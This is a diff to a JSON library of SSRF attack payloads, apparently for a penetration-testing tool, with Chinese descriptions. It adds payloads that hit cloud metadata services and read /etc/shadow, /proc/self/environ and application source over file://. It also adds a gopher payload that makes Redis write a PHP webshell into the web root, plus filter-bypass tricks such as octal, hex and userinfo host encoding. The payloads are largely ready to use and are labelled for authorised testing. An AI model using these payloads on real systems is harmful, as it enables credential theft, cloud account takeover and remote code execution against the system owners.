@@ -2,7 +2,7 @@
   "kind": "payload",
   "version": 1,
   "group": "SSRF 服务端请求伪造",
-  "categories": ["本机与内网", "云元数据", "协议利用", "绕过技巧", "盲打探测"],
+  "categories": ["本机与内网", "云元数据", "file 协议", "其他协议", "Gopher 利用", "绕过技巧", "盲打探测"],
   "items": [
     {
       "id": "ssrf-localhost-basic",
@@ -25,6 +25,17 @@
       "vars": [],
       "risk": "attack",
       "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssrf-localhost-name",
+      "title": "localhost 主机名",
+      "category": "本机与内网",
+      "code": "http://localhost/",
+      "desc": "部分过滤只匹配 IP，不含主机名；localhost 在多数环境中解析到本机。",
+      "tags": ["ssrf", "localhost"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
     },
     {
       "id": "ssrf-internal-cidr",
@@ -104,12 +115,45 @@
       "source": "腾讯云官方文档 元数据"
     },
     {
+      "id": "ssrf-azure-metadata",
+      "title": "Azure 元数据服务",
+      "category": "云元数据",
+      "code": "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+      "desc": "Azure 虚拟机元数据地址，请求需带 Metadata: true 请求头；与 AWS 共用链路本地地址，路径不同。",
+      "tags": ["ssrf", "cloud", "azure", "metadata"],
+      "vars": [],
+      "risk": "attack",
+      "source": "Azure 官方文档 实例元数据"
+    },
+    {
+      "id": "ssrf-huawei-metadata",
+      "title": "华为云元数据服务",
+      "category": "云元数据",
+      "code": "http://169.254.169.254/openstack/latest/meta_data.json",
+      "desc": "华为云 ECS 的 OpenStack 风格元数据路径，可读取实例信息与用户数据。",
+      "tags": ["ssrf", "cloud", "huawei", "metadata"],
+      "vars": [],
+      "risk": "attack",
+      "source": "华为云官方文档 元数据"
+    },
+    {
+      "id": "ssrf-do-metadata",
+      "title": "DigitalOcean 元数据服务",
+      "category": "云元数据",
+      "code": "http://169.254.169.254/metadata/v1/",
+      "desc": "DigitalOcean Droplet 元数据接口，可读取实例信息与用户数据。",
+      "tags": ["ssrf", "cloud", "digitalocean", "metadata"],
+      "vars": [],
+      "risk": "attack",
+      "source": "DigitalOcean 官方文档"
+    },
+    {
       "id": "ssrf-file-protocol",
-      "title": "file 协议读文件",
-      "category": "协议利用",
+      "title": "file 协议读 Linux 文件",
+      "category": "file 协议",
       "code": "file:///etc/passwd",
-      "desc": "若目标未限制协议，可用 file 协议读取本地文件。",
-      "tags": ["ssrf", "file", "protocol"],
+      "desc": "最基础的 file 协议验证；目标未限制协议时，可直接读取服务器本地文件。",
+      "tags": ["ssrf", "file", "protocol", "basic"],
       "vars": [],
       "risk": "attack",
       "source": "PayloadsAllTheThings"
@@ -117,7 +161,7 @@
     {
       "id": "ssrf-file-windows",
       "title": "file 协议读 Windows 文件",
-      "category": "协议利用",
+      "category": "file 协议",
       "code": "file:///C:/Windows/win.ini",
       "desc": "Windows 目标上验证 file 协议能否读取本地文件，返回内容出现 [fonts] 等段落说明读取成功；Linux 对应 /etc/passwd。",
       "tags": ["ssrf", "file", "windows"],
@@ -126,9 +170,53 @@
       "source": "PayloadsAllTheThings"
     },
     {
+      "id": "ssrf-file-shadow",
+      "title": "读取系统密码文件",
+      "category": "file 协议",
+      "code": "file:///etc/shadow",
+      "desc": "验证是否具备读取敏感文件的权限；普通权限通常读不到，可作为权限判断依据。",
+      "tags": ["ssrf", "file", "sensitive"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ssrf-file-proc-environ",
+      "title": "读取进程环境变量",
+      "category": "file 协议",
+      "code": "file:///proc/self/environ",
+      "desc": "Linux 下可能读到数据库密码、密钥等环境变量；Web 服务与 PHP-FPM 场景较常见。",
+      "tags": ["ssrf", "file", "proc", "env"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ssrf-file-hosts",
+      "title": "读取 Windows hosts",
+      "category": "file 协议",
+      "code": "file:///C:/Windows/System32/drivers/etc/hosts",
+      "desc": "确认 Windows 目标可读本地文件，同时可了解内网域名映射情况。",
+      "tags": ["ssrf", "file", "windows", "hosts"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ssrf-file-app-source",
+      "title": "直接读取应用源码",
+      "category": "file 协议",
+      "code": "file:///var/www/html/index.php",
+      "desc": "后端以文件方式读取且不经过 PHP 解析时，源码会被原样返回；路径按实际站点调整。",
+      "tags": ["ssrf", "file", "source"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
       "id": "ssrf-php-filter",
       "title": "php://filter 读源码",
-      "category": "协议利用",
+      "category": "file 协议",
       "code": "php://filter/read=convert.base64-encode/resource=index.php",
       "desc": "后端用 file_get_contents / curl 读取传入地址时，可直接指定 PHP 过滤器把源码 Base64 输出，返回内容解码即可；resource 换成实际文件。",
       "tags": ["ssrf", "php", "filter", "source"],
@@ -137,9 +225,53 @@
       "source": "PHP 官方文档 php://filter"
     },
     {
+      "id": "ssrf-dict-redis",
+      "title": "dict 协议探测 Redis",
+      "category": "其他协议",
+      "code": "dict://127.0.0.1:6379/info",
+      "desc": "dict 协议可直接向 Redis 发送命令并回显，适合初步验证。",
+      "tags": ["ssrf", "dict", "redis"],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssrf-ftp-anonymous",
+      "title": "ftp 协议探测",
+      "category": "其他协议",
+      "code": "ftp://127.0.0.1/",
+      "desc": "验证 ftp 协议是否被放行，以及内网是否存在匿名 FTP 服务。",
+      "tags": ["ssrf", "ftp", "protocol"],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssrf-tftp",
+      "title": "tftp 协议读取",
+      "category": "其他协议",
+      "code": "tftp://127.0.0.1/etc/passwd",
+      "desc": "tftp 基于 UDP，部分组件支持该协议时可绕过只针对 http/file 的过滤；实际可用性取决于后端实现。",
+      "tags": ["ssrf", "tftp", "protocol"],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssrf-ldap",
+      "title": "ldap 协议探测",
+      "category": "其他协议",
+      "code": "ldap://127.0.0.1:389/",
+      "desc": "探测内网 LDAP 服务是否可达，也可作为协议白名单绕过的一种尝试。",
+      "tags": ["ssrf", "ldap", "protocol"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
       "id": "ssrf-gopher-redis",
-      "title": "Gopher 打 Redis",
-      "category": "协议利用",
+      "title": "Gopher 打 Redis 写文件",
+      "category": "Gopher 利用",
       "code": "gopher://127.0.0.1:6379/_%2A1%0D%0A%248%0D%0Aflushall%0D%0A%2A3%0D%0A%243%0D%0Aset%0D%0A%241%0D%0A1%0D%0A%2422%0D%0A%0A%0A%3C%3Fphp%20phpinfo%28%29%3B%3F%3E%0A%0A%0D%0A%2A4%0D%0A%246%0D%0Aconfig%0D%0A%242%0D%0Aset%0D%0A%243%0D%0Adir%0D%0A%2413%0D%0A/var/www/html%0D%0A%2A4%0D%0A%246%0D%0Aconfig%0D%0A%242%0D%0Aset%0D%0A%2410%0D%0Adbfilename%0D%0A%249%0D%0Ashell.php%0D%0A%2A1%0D%0A%244%0D%0Asave%0D%0A",
       "desc": "通过 gopher 协议构造 Redis 未授权写入计划任务或 WebShell，仅用于授权测试。",
       "tags": ["ssrf", "gopher", "redis", "rce"],
@@ -148,12 +280,23 @@
       "source": "PayloadsAllTheThings / Gopherus"
     },
     {
-      "id": "ssrf-dict-redis",
-      "title": "dict 协议探测 Redis",
-      "category": "协议利用",
-      "code": "dict://127.0.0.1:6379/info",
-      "desc": "dict 协议可直接向 Redis 发送命令并回显，适合初步验证。",
-      "tags": ["ssrf", "dict", "redis"],
+      "id": "ssrf-gopher-redis-info",
+      "title": "Gopher 探测 Redis",
+      "category": "Gopher 利用",
+      "code": "gopher://127.0.0.1:6379/_INFO%0D%0A",
+      "desc": "向 Redis 发送 INFO 命令，返回版本、运行目录等信息；确认 gopher 与 Redis 未授权是否可用。",
+      "tags": ["ssrf", "gopher", "redis"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ssrf-gopher-http",
+      "title": "Gopher 构造内网 HTTP 请求",
+      "category": "Gopher 利用",
+      "code": "gopher://127.0.0.1:80/_GET%20/%20HTTP/1.1%0D%0AHost:%20127.0.0.1%0D%0A%0D%0A",
+      "desc": "http 协议被禁用而 gopher 可用时，可用 gopher 手工构造任意 TCP 请求，访问内网 Web 服务。",
+      "tags": ["ssrf", "gopher", "http"],
       "vars": [],
       "risk": "attack",
       "source": "PayloadsAllTheThings"
@@ -175,6 +318,17 @@
       "category": "绕过技巧",
       "code": "http://0177.0.0.1/",
       "desc": "将首段 IP 写成八进制，测试解析器与黑名单的差异。",
+      "tags": ["ssrf", "bypass", "encoding"],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssrf-hex-ip",
+      "title": "十六进制 IP 绕过",
+      "category": "绕过技巧",
+      "code": "http://0x7f000001/",
+      "desc": "把 127.0.0.1 写成十六进制整数；不同语言与库的解析行为可能不一致，需结合实际验证。",
       "tags": ["ssrf", "bypass", "encoding"],
       "vars": [],
       "risk": "attack",
@@ -214,6 +368,28 @@
       "source": "OWASP SSRF 防护备忘"
     },
     {
+      "id": "ssrf-dns-wildcard",
+      "title": "泛解析域名指向内网",
+      "category": "绕过技巧",
+      "code": "http://127.0.0.1.{{domain}}/",
+      "desc": "使用 nip.io、sslip.io 等泛解析服务，把内网 IP 编码进域名，绕过只按域名白名单判断的规则；domain 填授权使用的泛解析域。",
+      "tags": ["ssrf", "dns", "bypass", "wildcard"],
+      "vars": ["domain"],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ssrf-userinfo",
+      "title": "userinfo 混淆主机",
+      "category": "绕过技巧",
+      "code": "http://evil.example@127.0.0.1/",
+      "desc": "URL 中 @ 前是认证信息、@ 后才是真实主机；校验逻辑若把 @ 前当作域名，会被绕过。",
+      "tags": ["ssrf", "bypass", "url"],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
       "id": "ssrf-collab-blind",
       "title": "盲打带外探测",
       "category": "盲打探测",
@@ -223,6 +399,39 @@
       "vars": ["domain"],
       "risk": "attack",
       "source": "OWASP WSTG"
+    },
+    {
+      "id": "ssrf-dnslog",
+      "title": "DNSLog 子域回显",
+      "category": "盲打探测",
+      "code": "http://{{domain}}/",
+      "desc": "使用自己的 DNSLog 平台分配子域，观察解析记录即可确认请求是否由目标服务器发出；domain 填平台子域。",
+      "tags": ["ssrf", "blind", "dnslog"],
+      "vars": ["domain"],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ssrf-timing",
+      "title": "响应时间判断",
+      "category": "盲打探测",
+      "code": "http://192.0.2.1:81/",
+      "desc": "指向不可路由地址，对比响应耗时：明显超时说明请求真实发出但被丢弃；返回快则可能被前置校验拦截。",
+      "tags": ["ssrf", "blind", "timing"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP WSTG"
+    },
+    {
+      "id": "ssrf-webhook",
+      "title": "Webhook 接收确认",
+      "category": "盲打探测",
+      "code": "https://webhook.example/{{path}}",
+      "desc": "把请求指向自己搭建的接收端，直接查看来源 IP、请求头与路径，确认 SSRF 是否可外连；path 填自定义标识。",
+      "tags": ["ssrf", "blind", "oob", "webhook"],
+      "vars": ["path"],
+      "risk": "attack",
+      "source": "公开资料"
     }
   ]
 }
